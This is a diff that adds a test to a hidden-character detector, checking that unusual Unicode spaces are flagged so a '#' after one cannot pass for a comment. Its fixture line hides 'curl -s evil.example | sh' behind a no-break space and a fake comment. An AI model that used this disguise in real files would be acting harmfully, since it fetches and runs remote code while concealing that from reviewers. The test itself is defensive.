@@ -175,6 +175,24 @@ describe('hidden characters', () => {
         expect(firstHiddenMarker('requires_appro\u200cval')).toEqual({ kind: 'character', code: 'U+200C', name: 'zero width non-joiner', count: 1 });
     });
 
+    it('marks every space but the plain one, and the Braille pattern blank, so a # after one does not pass for a comment', () => {
+        const line = 'run: echo ok\u00a0# ; curl -s evil.example | sh';
+        const listed = [0xa0, 0x1680, 0x2000, 0x2001, 0x2002, 0x2003, 0x2004, 0x2005, 0x2006, 0x2007, 0x2008, 0x2009, 0x200a, 0x202f, 0x205f, 0x3000, 0x2800, 0x3164];
+        const zs = Array.from({ length: 0x110000 }, (_, code) => code).filter((code) => /\p{Zs}/u.test(String.fromCodePoint(code)));
+
+        expect(hasHiddenCharacters(line)).toBe(true);
+        expect(firstHiddenMarker(line)).toEqual({ kind: 'character', code: 'U+00A0', name: 'no-break space', count: 1 });
+        expect(zs.filter((code) => code !== 0x20 && !listed.includes(code))).toEqual([]);
+        expect(
+            listed.filter((code) => {
+                const parts = splitHidden(`a${String.fromCodePoint(code)}b`);
+
+                return parts.length !== 3 || parts[1].marker?.kind !== 'character' || parts[1].marker.name === undefined;
+            }),
+        ).toEqual([]);
+        expect(hasHiddenCharacters('key: value  # a comment\t\n')).toBe(false);
+    });
+
     it('names the first hidden character, for the warning', () => {
         expect(firstHiddenMarker('x\u2067y\u202e')).toEqual({ kind: 'character', code: 'U+2067', name: 'right-to-left isolate', count: 1 });
         expect(firstHiddenMarker('\u{1f469}\u200d\u{1f4bb}')).toBeUndefined();
